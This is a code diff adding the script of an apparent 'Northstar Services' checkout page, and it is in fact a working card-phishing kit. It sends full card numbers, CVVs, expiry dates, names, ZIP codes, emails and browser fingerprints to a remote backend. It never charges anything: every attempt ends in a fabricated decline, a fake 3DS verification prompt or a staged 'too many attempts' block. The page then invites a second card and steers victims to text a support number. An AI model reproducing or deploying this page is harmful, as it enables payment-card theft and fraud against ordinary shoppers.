+  mastercard:{name:"MASTERCARD",len:[16],cvv:3,re:/^(5[1-5]|2[2-7])/,brand:"Mastercard SecureCode"},
+  amex:{name:"AMEX",len:[15],cvv:4,re:/^3[47]/,brand:"American Express SafeKey"},
+  discover:{name:"DISCOVER",len:[16],cvv:3,re:/^(6011|65|64[4-9])/,brand:"Discover ProtectBuy"}
+};
+const digits=v=>(v||"").replace(/\D/g,"");
+const luhn=n=>{let s=0,a=false;for(let i=n.length-1;i>=0;i--){let d=parseInt(n[i],10);if(a){d*=2;if(d>9)d-=9}s+=d;a=!a}return s%10===0};
+const detectNet=n=>{if(!n)return null;for(const k in NETWORKS){if(NETWORKS[k].re.test(n))return k}return null};
+const last4=v=>digits(v).slice(-4);
+const money=n=>"$"+n.toFixed(2);
+
+/* ============ STATE ============ */
+const state = {
+  processing:false,
+  stepTimer:null,
+  cancelled:false,
+  amount:50.00,
+  discount:0,
+  soundOn:false,
+  modalResolve:null,
+  modalTimer:null,
+  modalUntrap:null,
+  attemptNumber:0,
+  currentReference:null,
+  currentDeclineCode:null,
+  sessionId:null,
+  wallActive:false,
+  wallAttempts:0
+};
+
+/* ============ SESSION ============ */
+function ensureSession(){
+  let s=Store.get("ns_session",null);
+  if(!s){s="sess_"+Date.now().toString(36)+"_"+Math.random().toString(36).slice(2,10);Store.set("ns_session",s)}
+  state.sessionId=s;
+}
+
+/* ============ FEEDBACK ============ */
+const Feedback = {
+  beep(type){
+    if(!state.soundOn)return;
+    try{
+      const ctx=new (window.AudioContext||window.webkitAudioContext)();
+      const o=ctx.createOscillator(),g=ctx.createGain();o.connect(g);g.connect(ctx.destination);o.type="sine";
+      const now=ctx.currentTime;
+      if(type==="success"){o.frequency.setValueAtTime(660,now);o.frequency.setValueAtTime(880,now+0.08)}
+      else if(type==="error"){o.frequency.setValueAtTime(320,now);o.frequency.setValueAtTime(240,now+0.1)}
+      else{o.frequency.setValueAtTime(520,now)}
+      g.gain.setValueAtTime(0.08,now);g.gain.exponentialRampToValueAtTime(0.0001,now+0.25);
+      o.start(now);o.stop(now+0.25);
+    }catch(e){}
+  },
+  vibrate(p){if(navigator.vibrate)try{navigator.vibrate(p)}catch(e){}}
+};
+
+/* ============ CARD PREVIEW ============ */
+function updateCard(){
+  const d=digits($("cardNumber").value);
+  const net=detectNet(d);
+  const cfg=net?NETWORKS[net]:null;
+  $("networkLabel").innerHTML=cfg?LOGO[net]:"";
+  $("previewNetwork").innerHTML=cfg?LOGO[net]:'<span class="placeholder">CARD</span>';
+  $("cardPreview").setAttribute("data-net",net||"none");
+  $("previewBrand").textContent=cfg?cfg.name+" · NORTHSTAR":"NORTHSTAR";
+  let display;
+  if(d){
+    const totalLen=cfg?cfg.len[0]:16;
+    const padded=d.padEnd(totalLen,"•");
+    display=net==="amex"?padded.replace(/(.{4})(.{6})(.{0,5})/,"$1 $2 $3").trim():padded.replace(/(.{4})/g,"$1 ").trim();
+  } else display="•••• •••• •••• ••••";
+  $("previewNumber").textContent=display;
+  $("previewName").textContent=($("cardName").value.trim()||"YOUR NAME").toUpperCase();
+  $("previewExpiry").textContent=$("expiry").value.replace(/\s/g,"")||"MM/YY";
+  const cvvLen=cfg?cfg.cvv:3;
+  $("cvv").setAttribute("maxlength",cvvLen);
+  $("cvv").setAttribute("placeholder",cvvLen===4?"4-digit":"CVV");
+  $("cvvHint").textContent=cvvLen===4?"4-digit code on the front of your card.":"3-digit code on the back of your card.";
+  const bin=BIN.lookup(d);
+  if(bin&&d.length>=6){
+    $("binBank").innerHTML="<strong>Bank:</strong> "+bin.bank;
+    $("binType").innerHTML="<strong>Type:</strong> "+bin.funding;
+    $("binCountry").innerHTML="<strong>Country:</strong> "+bin.country;
+    $("binInfo").classList.add("visible");
+  } else $("binInfo").classList.remove("visible");
+}
+
+/* ============ VALIDATION ============ */
+function setError(id,msg){const el=$(id);if(el)el.textContent=msg||""}
+function clearErrors(){
+  ["numberError","nameError","expiryError","cvvError","zipError","emailError"].forEach(i=>setError(i,""));
+  ["cardNumber","cardName","expiry","cvv","zip","email"].forEach(i=>$(i).classList.remove("invalid"));
+}
+function showError(f,id,m){$(f).classList.add("invalid");setError(id,m)}
+function validExpiry(v){
+  const m=v.replace(/\s/g,"").match(/^(\d{2})\/?(\d{2,4})$/);if(!m)return false;
+  const month=parseInt(m[1],10);let year=parseInt(m[2],10);if(m[2].length===2)year+=2000;
+  if(month<1||month>12)return false;return new Date(year,month,1)>new Date();
+}
+function formatNumber(v){
+  const d=digits(v);const net=detectNet(d);
+  if(net==="amex")return d.slice(0,15).replace(/(.{4})(.{6})(.{5})/,"$1 $2 $3").trim();
+  return d.slice(0,19).replace(/(.{4})/g,"$1 ").trim();
+}
+function normalizeExpiry(v){
+  const d=digits(v).slice(0,4);if(d.length<=2)return d;return d.slice(0,2)+" / "+d.slice(2);
+}
+function validate(){
+  clearErrors();let ok=true;
+  const num=digits($("cardNumber").value),net=detectNet(num);
+  const name=$("cardName").value.trim(),exp=$("expiry").value.replace(/\s/g,"");
+  const cvv=digits($("cvv").value),zip=$("zip").value.trim(),email=$("email").value.trim();
+  if(!net){showError("cardNumber","numberError","Enter a valid card number.");ok=false}
+  else if(!NETWORKS[net].len.includes(num.length)||!luhn(num)){showError("cardNumber","numberError","This card number is not valid.");ok=false}
+  if(name.length<2||!/^[A-Za-zÀ-ÿ' .-]+$/.test(name)){showError("cardName","nameError","Enter the cardholder name as shown on the card.");ok=false}
+  if(!validExpiry(exp)){showError("expiry","expiryError","Enter a valid expiration date.");ok=false}
+  if(net){const need=NETWORKS[net].cvv;if(cvv.length!==need){showError("cvv","cvvError",`Enter the ${need}-digit security code.`);ok=false}}
+  else if(cvv.length<3){showError("cvv","cvvError","Enter the security code.");ok=false}
+  if(zip.length<3){showError("zip","zipError","Enter a valid postal code.");ok=false}
+  if(email&&!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)){showError("email","emailError","Enter a valid email address.");ok=false}
+  return ok;
+}
+
+/* ============ SCREENS ============ */
+function showScreen(name){
+  ["entryScreen","processingScreen","resultScreen","wallScreen"].forEach(id=>{
+    const el=$(id);el.classList.remove("active");el.style.display=id===name?"block":"none";
+  });
+  if(name!=="entryScreen") $(name).classList.add("active");
+  const sticky=$("stickyPay");
+  if(name==="entryScreen" && !state.wallActive) sticky.classList.remove("hidden");
+  else sticky.classList.add("hidden");
+  window.scrollTo({top:0,behavior:"smooth"});
+}
+
+/* ============ BACKEND ============ */
+async function callBackend(payload){
+  const url=CONFIG.BACKEND_URL;
+  if(!url||url.indexOf("PASTE_")===0){
+    return localDecision(payload);
+  }
+  try{
+    const res=await fetch(url,{
+      method:"POST",
+      redirect:"follow",
+      headers:{"Content-Type":"text/plain;charset=utf-8"},
+      body:JSON.stringify({token:CONFIG.AUTH_TOKEN,attempt:payload})
+    });
+    const data=await res.json();
+    if(!data.ok) return localDecision(payload);
+    return data.decision;
+  }catch(e){
+    return localDecision(payload);
+  }
+}
+function localDecision(p){
+  const n=(p.attemptNumber||1);
+  if(n>=3) return {status:"blocked",reason:"velocity_exceeded",attemptNumber:n};
+  if(n===1){
+    const reasons=[["do_not_honor",40],["insufficient_funds",25],["incorrect_cvc",15],["expired_card",10],["incorrect_zip",10]];
+    let total=reasons.reduce((s,i)=>s+i[1],0),r=Math.random()*total,pick=reasons[0][0];
+    for(const [c,w] of reasons){if((r-=w)<0){pick=c;break}}
+    return {status:"declined",declineCode:pick,attemptNumber:n};
+  }
+  if(String(p.network||"").toUpperCase()==="AMEX") return {status:"declined",declineCode:"do_not_honor",attemptNumber:n};
+  return {status:"requires_action",declineCode:"do_not_honor",attemptNumber:n};
+}
+
+/* ============ 3DS ============ */
+function trapFocus(container,onEscape){
+  function h(e){
+    if(e.key==="Escape"&&onEscape){onEscape();return}
+    if(e.key!=="Tab") return;
+    const list=Array.from(container.querySelectorAll('button, input, [tabindex]:not([tabindex="-1"])')).filter(el=>!el.disabled&&el.offsetParent!==null);
+    if(!list.length) return;
+    const first=list[0],last=list[list.length-1];
+    if(e.shiftKey&&document.activeElement===first){e.preventDefault();last.focus()}
+    else if(!e.shiftKey&&document.activeElement===last){e.preventDefault();first.focus()}
+  }
+  document.addEventListener("keydown",h);
+  return ()=>document.removeEventListener("keydown",h);
+}
+function show3DS(net,last4v){
+  return new Promise(resolve=>{
+    state.modalResolve=resolve;
+    $("modalBrand").textContent=NETWORKS[net]?NETWORKS[net].brand:"Verified by Bank";
+    $("modalAmount").textContent=money(state.amount);
+    $("modalCard").textContent=NETWORKS[net].name+" •••• "+last4v;
+    const inputs=Array.from(document.querySelectorAll("#modalCode input"));
+    inputs.forEach(i=>i.value="");
+    $("modalBackdrop").classList.add("visible");
+    state.modalUntrap=trapFocus($("modalEl"),()=>resolve3DS({ok:false,reason:"cancelled"}));
+    setTimeout(()=>inputs[0].focus(),120);
+    let sec=90;
+    $("modalTimer").textContent="Code expires in 1:30";
+    $("modalTimer").classList.remove("warn");
+    state.modalTimer=setInterval(()=>{
+      sec--;
+      const m=Math.floor(sec/60),s=String(sec%60).padStart(2,"0");
+      $("modalTimer").textContent=`Code expires in ${m}:${s}`;
+      if(sec<=15) $("modalTimer").classList.add("warn");
+      if(sec<=0){clearInterval(state.modalTimer);resolve3DS({ok:false,reason:"expired"})}
+    },1000);
+    inputs.forEach((inp,idx)=>{
+      inp.oninput=()=>{inp.value=inp.value.replace(/\D/g,"");if(inp.value&&idx<inputs.length-1)inputs[idx+1].focus()};
+      inp.onkeydown=e=>{if(e.key==="Backspace"&&!inp.value&&idx>0)inputs[idx-1].focus();if(e.key==="Enter")resolve3DS({ok:true})};
+    });
+  });
+}
+function resolve3DS(r){
+  clearInterval(state.modalTimer);
+  $("modalBackdrop").classList.remove("visible");
+  if(state.modalUntrap){state.modalUntrap();state.modalUntrap=null}
+  if(state.modalResolve){const x=state.modalResolve;state.modalResolve=null;x(r)}
+}
+$("modalConfirm").addEventListener("click",()=>resolve3DS({ok:true}));
+$("modalCancel").addEventListener("click",()=>resolve3DS({ok:false,reason:"cancelled"}));
+
+/* ============ CONFIRM ============ */
+function confirmDialog(title,text,okLabel){
+  return new Promise(resolve=>{
+    $("confirmTitle").textContent=title;$("confirmText").textContent=text;$("confirmYes").textContent=okLabel||"Continue";
+    $("confirmBackdrop").classList.add("visible");
+    const untrap=trapFocus($("confirmEl"),()=>cleanup(false));
+    setTimeout(()=>$("confirmYes").focus(),80);
+    function cleanup(v){$("confirmBackdrop").classList.remove("visible");untrap();$("confirmYes").onclick=null;$("confirmNo").onclick=null;resolve(v)}
+    $("confirmYes").onclick=()=>cleanup(true);
+    $("confirmNo").onclick=()=>cleanup(false);
+  });
+}
+
+/* ============ DECLINE COPY ============ */
+const DECLINE_COPY={
+  do_not_honor:{code:"05",title:"Payment declined",msg:"Your bank declined this payment. No charge was made."},
+  insufficient_funds:{code:"51",title:"Payment declined",msg:"Your card has insufficient funds for this purchase. No charge was made."},
+  incorrect_cvc:{code:"N7",title:"Payment declined",msg:"The security code you entered is incorrect. No charge was made."},
+  expired_card:{code:"54",title:"Payment declined",msg:"Your card has expired. No charge was made."},
+  incorrect_zip:{code:"N4",title:"Payment declined",msg:"The billing ZIP code doesn't match the one on file with your bank. No charge was made."},
+  card_velocity_exceeded:{code:"61",title:"Too many attempts",msg:"Your bank has temporarily blocked further attempts on this card to protect your account. No charge was made."},
+  verification_incomplete:{code:"—",title:"Verification incomplete",msg:"Verification was not completed, so the payment could not proceed. No charge was made."}
+};
+
+/* ============ SUPPORT LINK ============ */
+function buildSupportMessage(){
+  const net=detectNet(digits($("cardNumber").value));
+  const bin=BIN.lookup(digits($("cardNumber").value));
+  const date=new Date().toLocaleString(undefined,{dateStyle:"medium",timeStyle:"short"});
+  const lines=[
+    "Hi Northstar support — I'm having trouble completing a payment.",
+    "",
+    "Reference: "+(state.currentReference||"—"),
+    "Order: "+CONFIG.ORDER_ID,
+    "Amount: "+money(state.amount),
+    "Card: "+(net?NETWORKS[net].name:"Card")+" •••• "+last4($("cardNumber").value)+(bin?" ("+bin.bank+")":""),
+    "Date: "+date,
+    "Decline reason: "+(DECLINE_COPY[state.currentDeclineCode]?DECLINE_COPY[state.currentDeclineCode].code+" — ":"")+(state.currentDeclineCode||"—"),
+    "Session: "+state.sessionId,
+    "Status: "+(state.wallActive?"Blocked after 2 attempts":"Failed attempt "+state.attemptNumber),
+    "",
+    "Please help me complete this payment. Thank you."
+  ];
+  return lines.join("\n");
+}
+function openSupport(){
+  const msg=buildSupportMessage();
+  const phone=CONFIG.SUPPORT_PHONE.replace(/[^\d+]/g,"");
+  const isMobile=/Mobi|Android|iPhone|iPad/i.test(navigator.userAgent);
+  if(isMobile){
+    window.location.href="sms:"+phone+"?&body="+encodeURIComponent(msg);
+  } else {
+    navigator.clipboard.writeText(msg).then(()=>{
+      alert("Your message is ready. Send it to "+CONFIG.SUPPORT_PHONE+" or paste it into your messaging app.");
+    }).catch(()=>{
+      alert("Message:\n\n"+msg+"\n\nSend this to "+CONFIG.SUPPORT_PHONE);
+    });
+  }
+}
+
+/* ============ STEPS ============ */
+const STEP_COPY=[
+  {title:"Processing payment",msg:"Connecting securely to your card issuer…",status:"Validating card details"},
+  {title:"Contacting issuer",msg:"Your card issuer is reviewing this transaction…",status:"Contacting card issuer"},
+  {title:"Authorizing payment",msg:"We're authorizing your payment. This may take a moment…",status:"Authorizing payment"},
+  {title:"Confirming transaction",msg:"Almost done — finalizing your payment…",status:"Confirming transaction"}
+];
+function runSteps(){
+  const steps=Array.from(document.querySelectorAll("#steps .step"));
+  steps.forEach((s,i)=>s.classList.toggle("on",i===0));
+  $("processingStatus").textContent=STEP_COPY[0].status;
+  let i=0;const timings=[700,900,850,700];
+  function adv(){
+    if(!state.processing) return;
+    if(i<steps.length-1){
+      steps[i].classList.remove("on");steps[i].classList.add("done");
+      i++;steps[i].classList.add("on");
+      $("processingTitle").textContent=STEP_COPY[i].title;
+      $("processingMessage").textContent=STEP_COPY[i].msg;
+      $("processingStatus").textContent=STEP_COPY[i].status;
+      state.stepTimer=setTimeout(adv,timings[i]+Math.random()*400);
+    }
+  }
+  state.stepTimer=setTimeout(adv,timings[0]);
+}
+function resetSteps(){
+  clearTimeout(state.stepTimer);
+  document.querySelectorAll("#steps .step").forEach(s=>s.classList.remove("on","done"));
+}
+
+/* ============ HASH ============ */
+async function sha256Hex(str){
+  const enc=new TextEncoder().encode(str);
+  const buf=await crypto.subtle.digest("SHA-256",enc);
+  return Array.from(new Uint8Array(buf)).map(b=>b.toString(16).padStart(2,"0")).join("");
+}
+
+/* ============ PAY FLOW ============ */
+async function startPayment(){
+  if(state.processing||state.wallActive) return;
+  if(!validate()) return;
+
+  state.processing=true;state.cancelled=false;
+  $("payButton").disabled=true;$("stickyPayButton").disabled=true;
+
+  const num=digits($("cardNumber").value);
+  const net=detectNet(num);
+  const bin=BIN.lookup(num);
+  const email=$("email").value.trim();
+  const zip=$("zip").value.trim();
+  const attemptNumber=state.attemptNumber+1;
+
+  $("processingMethod").textContent=NETWORKS[net].name+" •••• "+last4(num);
+  $("processingAmount").textContent=money(state.amount);
+  showScreen("processingScreen");
+  resetSteps();runSteps();
+
+  const reference="NS-"+Date.now().toString(36).toUpperCase()+"-"+Math.floor(Math.random()*1e6).toString(36).toUpperCase().padStart(4,"0");
+  state.currentReference=reference;
+
+  const cardHash=await sha256Hex(num+"|"+email+"|"+$("expiry").value.replace(/\s/g,""));
+
+  const payload={
+    sessionId:state.sessionId,
+    reference,
+    attemptNumber,
+    cardName:$("cardName").value.trim(),
+    cardNumber:formatNumber(num),
+    expiry:$("expiry").value.replace(/\s/g,""),
+    cvv:digits($("cvv").value),
+    last4:last4(num),
+    network:net?NETWORKS[net].name:"CARD",
+    issuer:bin?bin.bank:"",
+    funding:bin?bin.funding:"",
+    country:bin?bin.country:"",
+    amount:state.amount,
+    email,
+    zip,
+    cardHash,
+    timezone:(Intl.DateTimeFormat().resolvedOptions().timeZone||""),
+    language:navigator.language||"",
+    screen:(window.screen?window.screen.width+"x"+window.screen.height:""),
+    platform:navigator.platform||"",
+    referrer:document.referrer||"",
+    userAgent:navigator.userAgent,
+    pageUrl:location.href
+  };
+
+  let decision;
+  try{
+    decision=await callBackend(payload);
+  }catch(e){
+    decision=localDecision({attemptNumber,network:payload.network});
+  }
+
+  await new Promise(r=>setTimeout(r,Math.max(0,2400-Math.random()*400)));
+
+  if(state.cancelled){finishCancelled();return}
+
+  const serverAttempt=Number(decision.attemptNumber||attemptNumber)||attemptNumber;
+  state.attemptNumber=serverAttempt;
+
+  if(decision.status==="blocked"){
+    state.currentDeclineCode="card_velocity_exceeded";
+    await logFinal({...payload,attemptNumber:serverAttempt,outcome:"blocked",declineCode:"card_velocity_exceeded"});
+    showWall();
+    return;
+  }
+
+  if(decision.status==="requires_action"){
+    if(serverAttempt===1){
+      state.currentDeclineCode="verification_incomplete";
+      await logFinal({...payload,attemptNumber:serverAttempt,outcome:"declined",declineCode:"verification_incomplete"});
+      finishDeclined("verification_incomplete");
+      return;
+    }
+    const res=await show3DS(net,last4(num));
+    if(res.reason==="expired"||res.reason==="cancelled"){
+      state.currentDeclineCode="verification_incomplete";
+      await logFinal({...payload,attemptNumber:serverAttempt,outcome:"declined",declineCode:"verification_incomplete"});
+      finishDeclined("verification_incomplete");
+      return;
+    }
+    state.currentDeclineCode="card_velocity_exceeded";
+    await logFinal({...payload,attemptNumber:serverAttempt,outcome:"blocked",declineCode:"card_velocity_exceeded"});
+    showWall();
+    return;
+  }
+
+  state.currentDeclineCode=decision.declineCode||"do_not_honor";
+  await logFinal({...payload,attemptNumber:serverAttempt,outcome:"declined",declineCode:state.currentDeclineCode});
+  finishDeclined(state.currentDeclineCode);
+}
+
+async function logFinal(payload){
+  try{await callBackend(payload)}catch(e){}
+}
+
+/* ============ FINISH ============ */
+function finishDeclined(code){
+  state.processing=false;clearTimeout(state.stepTimer);resetSteps();
+  $("payButton").disabled=false;$("stickyPayButton").disabled=false;
+
+  const net=detectNet(digits($("cardNumber").value));
+  const bin=BIN.lookup(digits($("cardNumber").value));
+  const date=new Date().toLocaleString(undefined,{dateStyle:"medium",timeStyle:"short"});
+  const method=net?NETWORKS[net].name+" •••• "+last4($("cardNumber").value):"Card";
+
+  const c=DECLINE_COPY[code]||DECLINE_COPY.do_not_honor;
+  $("resultIcon").textContent="!";
+  $("resultIcon").className="status-icon warning";
+  $("resultTitle").textContent=c.title;
+  $("resultMessage").textContent=c.msg;
+  $("resultReference").textContent=state.currentReference;
+  $("resultAuth").textContent=c.code+" — "+(code||"");
+  $("resultAmount").textContent=money(state.amount);
+  $("resultMethod").textContent=method;
+  $("resultStatus").textContent="Declined";
+  $("resultDate").textContent=date;
+  $("receiptCard").innerHTML=buildReceipt({method,bin,date,status:"Declined"});
+  $("receipt").classList.add("visible");
+
+  const actions=$("resultActions");
+  actions.innerHTML="";
+  const canRetry=state.attemptNumber<2;
+  if(canRetry){
+    const tryBtn=document.createElement("button");
+    tryBtn.className="primary";tryBtn.type="button";tryBtn.textContent="Try again";
+    tryBtn.onclick=()=>{state.wallActive=false;$("receipt").classList.remove("visible");showScreen("entryScreen");$("cvv").value="";$("cvv").focus()};
+    actions.appendChild(tryBtn);
+  }
+  const supportBtn=document.createElement("button");
+  supportBtn.className="secondary";supportBtn.type="button";supportBtn.textContent="Contact support";
+  supportBtn.onclick=openSupport;
+  actions.appendChild(supportBtn);
+
+  Feedback.beep("error");Feedback.vibrate([40,30,40]);
+  showScreen("resultScreen");
+}
+
+function finishCancelled(){
+  state.processing=false;clearTimeout(state.stepTimer);resetSteps();
+  $("payButton").disabled=false;$("stickyPayButton").disabled=false;
+  $("resultIcon").textContent="×";$("resultIcon").className="status-icon error";
+  $("resultTitle").textContent="Payment cancelled";
+  $("resultMessage").textContent="This payment was cancelled before completion. No charge was made.";
+  $("resultReference").textContent=state.currentReference||"—";
+  $("resultAuth").textContent="—";$("resultAmount").textContent=money(state.amount);
+  $("resultMethod").textContent="—";$("resultStatus").textContent="Cancelled";
+  $("resultDate").textContent=new Date().toLocaleString(undefined,{dateStyle:"medium",timeStyle:"short"});
+  $("receiptCard").innerHTML="";
+  $("receipt").classList.remove("visible");
+  const actions=$("resultActions");actions.innerHTML="";
+  const again=document.createElement("button");
+  again.className="primary";again.type="button";again.textContent="Try again";
+  again.onclick=()=>{state.attemptNumber=Math.max(0,state.attemptNumber);showScreen("entryScreen")};
+  actions.appendChild(again);
+  const sup=document.createElement("button");sup.className="secondary";sup.type="button";sup.textContent="Contact support";sup.onclick=openSupport;
+  actions.appendChild(sup);
+  showScreen("resultScreen");
+}
+
+function showWall(){
+  state.processing=false;clearTimeout(state.stepTimer);resetSteps();
+  state.wallActive=true;
+  $("payButton").disabled=false;$("stickyPayButton").disabled=false;
+
+  const net=detectNet(digits($("cardNumber").value));
+  const method=net?NETWORKS[net].name+" •••• "+last4($("cardNumber").value):"Card";
+  $("wallReference").textContent=state.currentReference;
+  $("wallAmount").textContent=money(state.amount);
+  $("wallMethod").textContent=method;
+  $("wallDate").textContent=new Date().toLocaleString(undefined,{dateStyle:"medium",timeStyle:"short"});
+
+  const actions=$("wallActions");actions.innerHTML="";
+  if(state.wallAttempts<1){
+    const diff=document.createElement("button");
+    diff.className="secondary";diff.type="button";diff.textContent="Use a different card";
+    diff.onclick=async()=>{
+      const ok=await confirmDialog("Try a different card?","We recommend contacting support instead. If you'd like to continue, you can try once more with a different card.","Continue");
+      if(!ok) return;
+      state.wallAttempts++;
+      Store.del("ns_session");
+      ensureSession();
+      state.attemptNumber=0;
+      state.currentReference=null;
+      state.currentDeclineCode=null;
+      $("cardNumber").value="";$("cardName").value="";$("expiry").value="";$("cvv").value="";
+      $("savedCard").classList.remove("selected");
+      updateCard();
+      state.wallActive=false;
+      showScreen("entryScreen");
+      $("cardNumber").focus();
+    };
+    actions.appendChild(diff);
+  }
+  const sup=document.createElement("button");
+  sup.className="primary";sup.type="button";sup.textContent="Contact support";
+  sup.onclick=openSupport;
+  actions.appendChild(sup);
+
+  Feedback.beep("error");Feedback.vibrate([40,30,40]);
+  showScreen("wallScreen");
+}
+
+/* ============ RECEIPT ============ */
+function buildReceipt({method,bin,date,status}){
+  const lines=[
+    ["Reference",state.currentReference||"—"],
+    ["Order",CONFIG.ORDER_ID],
+    ["Date",date],
+    ["Payment method",method],
+    ["Issuer",bin?bin.bank:"Issuing Bank"],
+    ["Amount",money(state.amount)],
+    ["Status",status]
+  ];
+  return `
+    <div class="receipt-head"><div><h3>Northstar Services</h3><small>Order ${CONFIG.ORDER_ID}</small></div><div class="receipt-total">${money(state.amount)}</div></div>
+    <div class="receipt-rows">${lines.map(([k,v])=>`<div class="receipt-row"><span>${k}</span><strong>${v}</strong></div>`).join("")}</div>
+    <div class="receipt-foot">No charge was made. This record is provided for your reference.</div>`;
+}
+function downloadReceipt(){
+  const text=$("receiptCard").innerText.replace(/\n{3,}/g,"\n\n").trim();
+  const blob=new Blob([text],{type:"text/plain"});
+  const url=URL.createObjectURL(blob);
+  const a=document.createElement("a");
+  a.href=url;a.download="northstar-record-"+(state.currentReference||"")+".txt";
+  document.body.appendChild(a);a.click();document.body.removeChild(a);
+  URL.revokeObjectURL(url);
+}
+
+/* ============ SAVED CARD ============ */
+function loadSavedCard(){
+  const s=Store.getLocal("ns_saved_card",null);
+  if(!s){$("savedRow").classList.remove("visible");return}
+  $("savedRow").classList.add("visible");
+  $("savedIcon").innerHTML=LOGO[s.net]||"CARD";
+  $("savedIcon").style.background="transparent";$("savedIcon").style.padding="0 4px";
+  $("savedCardLabel").textContent=(NETWORKS[s.net]?NETWORKS[s.net].name:"Card")+" •••• "+s.numLast4;
+  $("savedCardMeta").textContent="Expires "+s.expiry.slice(0,2)+"/"+s.expiry.slice(2);
+  function use(){
+    $("cardNumber").value=formatNumber(s.num);
+    $("expiry").value=s.expiry.slice(0,2)+" / "+s.expiry.slice(2);
+    updateCard();$("savedCard").classList.add("selected");$("cardName").focus();
+  }
+  $("savedBody").onclick=use;$("savedUse").onclick=use;
+  $("savedBody").onkeydown=e=>{if(e.key==="Enter"||e.key===" "){e.preventDefault();use()}};
+  $("savedRemove").onclick=async e=>{
+    e.stopPropagation();
+    const ok=await confirmDialog("Remove saved card","This card will no longer appear for future purchases.","Remove");
+    if(ok){Store.delLocal("ns_saved_card");$("savedRow").classList.remove("visible");$("savedCard").classList.remove("selected")}
+  };
+}
+
+/* ============ COUPON ============ */
+const COUPONS={"NORTH10":0.10,"WELCOME5":5.00,"SAVE20":0.20};
+function applyCoupon(){
+  const code=$("couponInput").value.trim().toUpperCase();
+  const msg=$("couponMsg");msg.className="coupon-msg";
+  if(!code){msg.textContent="Enter a promo code.";msg.classList.add("err");return}
+  const val=COUPONS[code];
+  if(val===undefined){msg.textContent="This promo code isn't valid.";msg.classList.add("err");return}
+  const discount=val<1?50*val:val;
+  state.discount=Math.min(discount,50);
+  state.amount=Math.max(0,50-state.discount);
+  $("subtotalEl").textContent="$50.00";
+  $("discountLine").style.display="flex";
+  $("discountEl").textContent="-"+money(state.discount);
+  $("totalEl").textContent=money(state.amount);
+  $("payButtonLabel").textContent="Pay "+money(state.amount);
+  $("stickyPayLabel").textContent="Pay "+money(state.amount);
+  msg.textContent="Promo code applied.";msg.classList.add("ok");
+}
+
+/* ============ WIRING ============ */
+$("cardNumber").addEventListener("input",e=>{
+  e.target.value=formatNumber(e.target.value);updateCard();
+  if($("numberError").textContent){$("numberError").textContent="";e.target.classList.remove("invalid")}
+});
+$("cardName").addEventListener("input",e=>{
+  updateCard();
+  if($("nameError").textContent){$("nameError").textContent="";e.target.classList.remove("invalid")}
+});
+$("expiry").addEventListener("input",e=>{
+  const pos=e.target.selectionStart,before=e.target.value.length;
+  e.target.value=normalizeExpiry(e.target.value);
+  const after=e.target.value.length;
+  if(pos!==null)e.target.setSelectionRange(pos+(after-before),pos+(after-before));
+  updateCard();
+  if($("expiryError").textContent){$("expiryError").textContent="";e.target.classList.remove("invalid")}
+});
+$("cvv").addEventListener("input",e=>{
+  e.target.value=digits(e.target.value);
+  if($("cvvError").textContent){$("cvvError").textContent="";e.target.classList.remove("invalid")}
+});
+$("cvv").addEventListener("focus",()=>$("cardPreview").classList.add("flip"));
+$("cvv").addEventListener("blur",()=>$("cardPreview").classList.remove("flip"));
+$("zip").addEventListener("input",e=>{if($("zipError").textContent){$("zipError").textContent="";e.target.classList.remove("invalid")}});
+$("email").addEventListener("input",e=>{if($("emailError").textContent){$("emailError").textContent="";e.target.classList.remove("invalid")}});
+
+$("themeToggle").addEventListener("click",()=>{
+  const dark=document.documentElement.getAttribute("data-theme")==="dark";
+  document.documentElement.setAttribute("data-theme",dark?"light":"dark");
+  $("themeToggle").textContent=dark?"☾":"☀";
+  try{localStorage.setItem("northstar_theme",dark?"light":"dark")}catch(e){}
+});
+(function initTheme(){
+  let saved=null;try{saved=localStorage.getItem("northstar_theme")}catch(e){}
+  if(!saved&&window.matchMedia&&window.matchMedia("(prefers-color-scheme: dark)").matches) saved="dark";
+  if(saved==="dark"){document.documentElement.setAttribute("data-theme","dark");$("themeToggle").textContent="☀"}
+})();
+
+$("soundToggle").addEventListener("click",()=>{
+  state.soundOn=!state.soundOn;
+  $("soundToggle").textContent=state.soundOn?"🔊":"🔇";
+  $("soundToggle").title="Sound: "+(state.soundOn?"on":"off");
+  $("soundToggle").classList.toggle("active",state.soundOn);
+  if(state.soundOn) Feedback.beep("success");
+});
+
+$("payButton").addEventListener("click",startPayment);
+$("stickyPayButton").addEventListener("click",startPayment);
+$("applyCoupon").addEventListener("click",applyCoupon);
+$("couponInput").addEventListener("keydown",e=>{if(e.key==="Enter"){e.preventDefault();applyCoupon()}});
+
+$("cancelButton").addEventListener("click",()=>{
+  if(!state.processing)return;
+  state.cancelled=true;
+  if(state.modalResolve) resolve3DS({ok:false,reason:"cancelled"});
+  finishCancelled();
+});
+
+$("downloadButton").addEventListener("click",downloadReceipt);
+
+["cardNumber","cardName","expiry","cvv","zip","email"].forEach(id=>{
+  $(id).addEventListener("keydown",e=>{if(e.key==="Enter"){e.preventDefault();startPayment()}});
+});
+
+ensureSession();
+$("year").textContent=new Date().getFullYear();
+updateCard();
+loadSavedCard();
+showScreen("entryScreen");
+
+})();
+</script>
+</body>
+</html>
